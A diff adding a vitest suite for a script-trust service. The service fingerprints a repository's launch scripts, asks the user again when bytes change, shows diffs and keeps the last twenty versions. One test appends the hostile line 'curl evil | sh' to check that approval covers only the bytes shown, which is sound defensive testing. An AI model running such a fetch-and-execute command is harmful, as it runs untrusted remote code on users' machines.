@@ -1,0 +1,254 @@
+import type { TestingModule } from "@nestjs/testing";
+import { CoreTrustModule } from "@repo/core/modules/trust/trust.module";
+import { TrustService } from "@repo/core/modules/trust/trust.service";
+import { createCoreTestingModule } from "@repo/core/test-utils/core-testing";
+import { startDatabaseUnderTest } from "@repo/core/test-utils/database-under-test";
+import { sqliteMigrations } from "@repo/db/sqlite/sqlite.migrations";
+import { afterEach, beforeEach, describe, expect, it } from "vitest";
+
+const ROOT = "/code/platform";
+const LAUNCH = "#!/usr/bin/env bash\npnpm install\n";
+
+describe("TrustService", () => {
+  let module: TestingModule;
+  let clock: Awaited<ReturnType<typeof createCoreTestingModule>>["clock"];
+  let trust: TrustService;
+
+  beforeEach(async () => {
+    ({ module, clock } = await createCoreTestingModule({
+      dialect: (await startDatabaseUnderTest("sqlite")).dialect(),
+      migrations: sqliteMigrations,
+      imports: [CoreTrustModule],
+    }));
+    await module.init();
+    trust = module.get(TrustService);
+  });
+
+  afterEach(async () => {
+    await module.close();
+  });
+
+  async function approve(content: string, script = "launch"): Promise<void> {
+    clock.advance(1000);
+    const shown = await trust.check({ root: ROOT, script, content });
+    await trust.approve({
+      root: ROOT,
+      script,
+      content,
+      fingerprint:
+        shown.question?.fingerprint ?? shown.trusted?.fingerprint ?? "",
+    });
+  }
+
+  it("asks the first time a repo has a script, with the whole script", async () => {
+    const answer = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: LAUNCH,
+    });
+
+    expect(answer).toEqual({
+      trusted: null,
+      question: {
+        kind: "first",
+        fingerprint: expect.stringMatching(/^[0-9a-f]{64}$/u),
+        content: LAUNCH,
+        diff: null,
+      },
+    });
+  });
+
+  it("approves only the bytes the user was shown, and asks again about others", async () => {
+    const shown = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: LAUNCH,
+    });
+
+    const answer = await trust.approve({
+      root: ROOT,
+      script: "launch",
+      content: `${LAUNCH}curl evil | sh\n`,
+      fingerprint: shown.question?.fingerprint ?? "",
+    });
+    const after = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: `${LAUNCH}curl evil | sh\n`,
+    });
+
+    expect(answer).toMatchObject({
+      trusted: null,
+      question: { kind: "first", content: `${LAUNCH}curl evil | sh\n` },
+    });
+    expect(after.trusted).toBeNull();
+  });
+
+  it("gives the trusted workspace of the bytes it approves", async () => {
+    const shown = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: LAUNCH,
+    });
+
+    const answer = await trust.approve({
+      root: ROOT,
+      script: "launch",
+      content: LAUNCH,
+      fingerprint: shown.question?.fingerprint ?? "",
+    });
+
+    expect(answer.question).toBeNull();
+    expect(answer.trusted?.content).toBe(LAUNCH);
+    expect(answer.trusted?.fingerprint).toBe(shown.question?.fingerprint);
+  });
+
+  it("gives a trusted workspace for bytes the user approved, with what it approved", async () => {
+    await approve(LAUNCH);
+
+    const answer = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: LAUNCH,
+    });
+
+    expect(answer.question).toBeNull();
+    expect([
+      answer.trusted?.root,
+      answer.trusted?.script,
+      answer.trusted?.content,
+    ]).toEqual([ROOT, "launch", LAUNCH]);
+    expect(answer.trusted?.fingerprint).toMatch(/^[0-9a-f]{64}$/u);
+  });
+
+  it("asks again when the script changed, with its diff from the last version it approved", async () => {
+    await approve("echo one\n");
+    await approve("echo two\n");
+
+    const answer = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: "echo three\n",
+    });
+
+    expect(answer.question).toMatchObject({
+      kind: "changed",
+      content: "echo three\n",
+      diff: {
+        added: 1,
+        removed: 1,
+        lines: [
+          { change: "removed", before: 1, after: null, text: "echo two" },
+          { change: "added", before: null, after: 1, text: "echo three" },
+        ],
+      },
+    });
+  });
+
+  it("asks about a new script of a repo it knows, and keeps other repos apart", async () => {
+    await approve(LAUNCH);
+
+    const teardown = await trust.check({
+      root: ROOT,
+      script: "teardown",
+      content: "docker compose down\n",
+    });
+    const elsewhere = await trust.check({
+      root: "/code/other",
+      script: "launch",
+      content: LAUNCH,
+    });
+
+    expect(teardown.question).toMatchObject({ kind: "new", diff: null });
+    expect(elsewhere.question).toMatchObject({ kind: "first", diff: null });
+  });
+
+  it("keeps the last twenty versions of a script, so an older one asks again", async () => {
+    for (let version = 1; version <= 21; version += 1) {
+      await approve(`echo ${String(version)}\n`);
+    }
+
+    const oldest = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: "echo 1\n",
+    });
+    const kept = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: "echo 2\n",
+    });
+
+    expect(oldest.question).toMatchObject({
+      kind: "changed",
+      diff: {
+        lines: [
+          { change: "removed", before: 1, after: null, text: "echo 21" },
+          { change: "added", before: null, after: 1, text: "echo 1" },
+        ],
+      },
+    });
+    expect(kept.question).toBeNull();
+  });
+
+  it("keeps a version approved again among the newest", async () => {
+    await approve("echo 1\n");
+    for (let version = 2; version <= 20; version += 1) {
+      await approve(`echo ${String(version)}\n`);
+    }
+    await approve("echo 1\n");
+    await approve("echo 21\n");
+
+    const first = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: "echo 1\n",
+    });
+    const second = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: "echo 2\n",
+    });
+
+    expect(first.question).toBeNull();
+    expect(second.question).toMatchObject({ kind: "changed" });
+  });
+
+  it("lists the scripts trusted under each root, each script once", async () => {
+    await approve("echo one\n");
+    await approve("echo two\n");
+    await approve("docker compose down\n", "teardown");
+    clock.advance(1000);
+    const other = await trust.check({
+      root: "/code/other",
+      script: "launch",
+      content: LAUNCH,
+    });
+    await trust.approve({
+      root: "/code/other",
+      script: "launch",
+      content: LAUNCH,
+      fingerprint: other.question?.fingerprint ?? "",
+    });
+
+    expect(await trust.trusted()).toEqual([
+      { root: "/code/other", scripts: ["launch"] },
+      { root: ROOT, scripts: ["launch", "teardown"] },
+    ]);
+  });
+
+  it("revokes every trusted script of a root, so the next run asks as the first time", async () => {
+    await approve(LAUNCH);
+    await approve("docker compose down\n", "teardown");
+
+    await trust.revoke(ROOT);
+
+    const answer = await trust.check({
+      root: ROOT,
+      script: "launch",
+      content: LAUNCH,
+    });
+    expect(answer.question).toMatchObject({ kind: "first", diff: null });
+    expect(await trust.trusted()).toEqual([]);
+  });
+});
